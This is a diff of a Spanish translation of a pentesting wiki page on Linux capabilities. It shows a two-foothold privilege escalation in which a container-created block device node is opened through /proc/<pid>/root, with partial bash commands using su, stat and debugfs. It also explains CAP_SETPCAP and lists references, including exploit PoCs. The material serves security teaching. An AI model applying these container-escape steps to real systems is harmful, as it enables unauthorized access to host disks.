-También existe una técnica distinta de **escalada local de privilegios con dos footholds** que no debe confundirse con el acceso directo a dispositivos del contenedor. Un proceso root en un contenedor que comparte el namespace de usuario inicial puede crear un nodo de dispositivo de bloques, mientras que un shell sin privilegios en el host, con un UID coincidente, abre ese nodo a través de `/proc/<container-pid>/root`. La apertura se evalúa entonces en el cgroup del shell del host, por lo que la denegación del device cgroup del contenedor deja de proteger el dispositivo.<sup>[[7]](#references)</sup>
+También existe una técnica distinta de **escalada local de privilegios con dos puntos de apoyo** que no debe confundirse con el acceso directo a dispositivos del contenedor. Un proceso root en un contenedor que comparte el espacio de nombres de usuario inicial puede crear un nodo de dispositivo de bloque, mientras que un shell sin privilegios en el host con un UID coincidente abre ese nodo mediante `/proc/<container-pid>/root`. La apertura se evalúa entonces en el cgroup del shell del host, por lo que la denegación del cgroup de dispositivos del contenedor deja de proteger el dispositivo.<sup>[[7]](#references)</sup>
 
-Dentro del contenedor, crea el nodo y mantén en ejecución un proceso con el UID del foothold existente en el host:
+Dentro del contenedor, crea el nodo y mantén en ejecución un proceso con el UID del punto de apoyo existente en el host:
 
 ```bash
 host_uid=1000 # Replace with the UID of the existing unprivileged host shell.
@@ -1673,7 +1673,7 @@ fi
 su -s /bin/sh "$bridge_user" -c 'sleep 600'
 ```
 
-Desde el shell del host existente con ese UID, identifica el PID del host del proceso del contenedor inactivo y usa la raíz de procfs como ruta al dispositivo:
+Desde el shell existente del host con ese UID, identifica el PID del host correspondiente al proceso inactivo del contenedor y usa su raíz de procfs como ruta al dispositivo:
 
 ```bash
 container_pid=<host-pid-of-the-matching-uid-process>
@@ -1681,42 +1681,42 @@ stat "/proc/${container_pid}/root/dev/ht-node-root"
 debugfs -R 'cat /etc/hostname' "/proc/${container_pid}/root/dev/ht-node-root"
 ```
 
-Esta cadena requiere ambos puntos de apoyo, un user namespace con mapeo de identidades o compartido, permiso para atravesar `/proc/<pid>/root` del objetivo, un dispositivo real con los números major/minor correctos y un cgroup externo que permita la apertura. `hidepid`, las reglas de acceso de ptrace, un LSM, la incompatibilidad del sistema de archivos o el remapeo del user namespace pueden impedirlo. La técnica histórica es valiosa precisamente porque explica cómo `/proc/<pid>/root` puede eludir la restricción del cgroup de dispositivos *del contenedor*; no afirma que `CAP_MKNOD` por sí sola permita escapar de un contenedor normalmente aislado.<sup>[[7]](#references)</sup>
+Esta cadena requiere ambos puntos de apoyo, un espacio de nombres de usuario con identidades asignadas o compartido, permiso para recorrer el `/proc/<pid>/root` de destino, un dispositivo real con los números mayor/menor correctos y que un cgroup externo permita la apertura. `hidepid`, las reglas de acceso de ptrace, un LSM, la incompatibilidad del sistema de archivos o la reasignación del espacio de nombres de usuario pueden impedirlo. La técnica histórica es valiosa precisamente porque explica cómo `/proc/<pid>/root` puede eludir la restricción del cgroup de dispositivos del *contenedor* ; no afirma que `CAP_MKNOD` por sí solo permita escapar de un contenedor normalmente aislado.<sup>[[7]](#references)</sup>
 
 ### CAP_SETPCAP
 
-En los kernels Linux actuales con file capabilities, **`CAP_SETPCAP`** permite que un thread agregue capacidades de su conjunto de límites a su conjunto heredable, elimine capacidades de su conjunto de límites y cambie sus securebits. No permite que un proceso otorgue arbitrariamente capacidades a otro proceso; ese comportamiento solo se aplica a kernels anteriores a la versión 2.6.25 que no admiten file capabilities.<sup>[[14]](#references)</sup>
+En los kernels Linux actuales con capacidades de archivo, **`CAP_SETPCAP`** permite a un hilo añadir capacidades de su conjunto de límites a su conjunto heredable, eliminar capacidades de su conjunto de límites y cambiar sus securebits. No permite que un proceso otorgue arbitrariamente capacidades a otro; ese comportamiento solo se aplica a kernels anteriores a la versión 2.6.25 que no admiten capacidades de archivo.<sup>[[14]](#references)</sup>
 
-La llamada al sistema `capset()` puede ajustar los conjuntos efectivo, permitido e heredable de un thread propio, pero el nuevo conjunto permitido no puede contener capacidades que no estén en el conjunto permitido existente, y las actualizaciones del conjunto heredable siguen sujetas a las restricciones del kernel.<sup>[[14]](#references)</sup>
+La llamada al sistema `capset()` puede ajustar los conjuntos efectivo, permitido y heredable de un hilo, pero el nuevo conjunto permitido no puede contener capacidades que no estén en el conjunto permitido existente, y las actualizaciones del conjunto heredable siguen sujetas a las restricciones del kernel.<sup>[[14]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Referencias
 
-- [1] [AttackDefense (Pentester Academy): laboratorios de escalada de privilegios con Linux capabilities](https://attackdefense.pentesteracademy.com)
-- [2] [Hacker's Grimoire: escalada de privilegios en Linux](https://vulp3cula.gitbook.io/hackers-grimoire/post-exploitation/privesc-linux)
-- [3] [Conceptos básicos de Linux Container: capabilities](https://www.schutzwerk.com/en/43/posts/linux_container_capabilities/)
-- [4] [Linux capabilities 101](https://linux-audit.com/linux-capabilities-101/)
-- [5] [Aprovechar las Linux capabilities](https://www.linuxjournal.com/article/5737)
-- [6] [Capabilities excesivas](https://0xn3va.gitbook.io/cheat-sheets/container/escaping/excessive-capabilities#cap_sys_module)
-- [7] [Abusar del acceso a los mount namespaces mediante /proc/pid/root](https://labs.reversec.com/posts/2020/06/abusing-access-to-mount-namespaces-through-procpidroot)
-- [8] [Linux Capabilities: por qué existen y cómo funcionan](https://blog.container-solutions.com/linux-capabilities-why-they-exist-and-how-they-work)
-- [9] [Comprender las capabilities en Linux](https://blog.ploetzli.ch/2014/understanding-linux-capabilities/)
-- [10] [PoC para eludir seccomp si ptrace está permitido](https://gist.github.com/thejh/8346f47e359adecd1d53)
+- [1] [AttackDefense (Pentester Academy): laboratorios de escalada de privilegios con capacidades de Linux](https://attackdefense.pentesteracademy.com)
+- [2] [Grimorio del hacker: escalada de privilegios en Linux](https://vulp3cula.gitbook.io/hackers-grimoire/post-exploitation/privesc-linux)
+- [3] [Conceptos básicos de los contenedores Linux: capacidades](https://www.schutzwerk.com/en/43/posts/linux_container_capabilities/)
+- [4] [Introducción a las capacidades de Linux](https://linux-audit.com/linux-capabilities-101/)
+- [5] [Aprovechar las capacidades de Linux](https://www.linuxjournal.com/article/5737)
+- [6] [Capacidades excesivas](https://0xn3va.gitbook.io/cheat-sheets/container/escaping/excessive-capabilities#cap_sys_module)
+- [7] [Abuso del acceso para montar espacios de nombres mediante /proc/pid/root](https://labs.reversec.com/posts/2020/06/abusing-access-to-mount-namespaces-through-procpidroot)
+- [8] [Capacidades de Linux: por qué existen y cómo funcionan](https://blog.container-solutions.com/linux-capabilities-why-they-exist-and-how-they-work)
+- [9] [Comprender las capacidades en Linux](https://blog.ploetzli.ch/2014/understanding-linux-capabilities/)
+- [10] [PoC para eludir seccomp si se permite ptrace](https://gist.github.com/thejh/8346f47e359adecd1d53)
 - [11] [Cómo escapar de varias soluciones chroot](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf)
 - [12] [shocker.c: exploit original de escape de Docker mediante CAP_DAC_READ_SEARCH, de Sebastian Krahmer](http://stealth.openwall.net/xSports/shocker.c)
-- [13] [Análisis de un exploit de escape de Docker](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)
-- [14] [capabilities(7): página del manual de Linux](https://man7.org/linux/man-pages/man7/capabilities.7.html)
-- [15] [proc_pid_status(5): página del manual de Linux](https://man7.org/linux/man-pages/man5/proc_pid_status.5.html)
-- [16] [pam_cap(8): página del manual de Linux](https://man7.org/linux/man-pages/man8/pam_cap.8.html)
-- [17] [capability.conf(5): página del manual de Ubuntu](https://manpages.ubuntu.com/manpages/bionic/man5/capability.conf.5.html)
-- [18] [systemd.exec(5): página del manual de Linux](https://man7.org/linux/man-pages/man5/systemd.exec.5.html)
-- [19] [Ejecución de contenedores: documentación de Docker](https://docs.docker.com/engine/containers/run/)
-- [20] [docker container run: documentación de Docker](https://docs.docker.com/reference/cli/docker/container/run)
-- [21] [cap_text_formats(7): página del manual de Linux](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html)
-- [22] [getpcaps(8): página del manual de Linux](https://man7.org/linux/man-pages/man8/getpcaps.8.html)
-- [23] [getcap(8): página del manual de Linux](https://man7.org/linux/man-pages/man8/getcap.8.html)
+- [13] [Docker breakout exploit analysis](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)
+- [14] [capabilities(7) - página del manual de Linux](https://man7.org/linux/man-pages/man7/capabilities.7.html)
+- [15] [proc_pid_status(5) - página del manual de Linux](https://man7.org/linux/man-pages/man5/proc_pid_status.5.html)
+- [16] [pam_cap(8) - página del manual de Linux](https://man7.org/linux/man-pages/man8/pam_cap.8.html)
+- [17] [capability.conf(5) - página del manual de Ubuntu](https://manpages.ubuntu.com/manpages/bionic/man5/capability.conf.5.html)
+- [18] [systemd.exec(5) - página del manual de Linux](https://man7.org/linux/man-pages/man5/systemd.exec.5.html)
+- [19] [Ejecución de contenedores - Documentación de Docker](https://docs.docker.com/engine/containers/run/)
+- [20] [docker container run - Docker Docs](https://docs.docker.com/reference/cli/docker/container/run)
+- [21] [cap_text_formats(7) - página del manual de Linux](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html)
+- [22] [getpcaps(8) - página del manual de Linux](https://man7.org/linux/man-pages/man8/getpcaps.8.html)
+- [23] [getcap(8) - página del manual de Linux](https://man7.org/linux/man-pages/man8/getcap.8.html)
 - [24] [amicontained](https://github.com/genuinetools/amicontained)
-- [25] [setcap(8): página del manual de Linux](https://man7.org/linux/man-pages/man8/setcap.8.html)
-- [26] [capsh(1): página del manual de Linux](https://man7.org/linux/man-pages/man1/capsh.1.html)
-- [27] [ioctl_iflags(2): página del manual de Linux](https://man7.org/linux/man-pages/man2/ioctl_iflags.2.html)
+- [25] [setcap(8) - página del manual de Linux](https://man7.org/linux/man-pages/man8/setcap.8.html)
+- [26] [capsh(1) - página del manual de Linux](https://man7.org/linux/man-pages/man1/capsh.1.html)
+- [27] [ioctl_iflags(2) - página del manual de Linux](https://man7.org/linux/man-pages/man2/ioctl_iflags.2.html)
 
 {{#include ../../banners/hacktricks-training.md}}
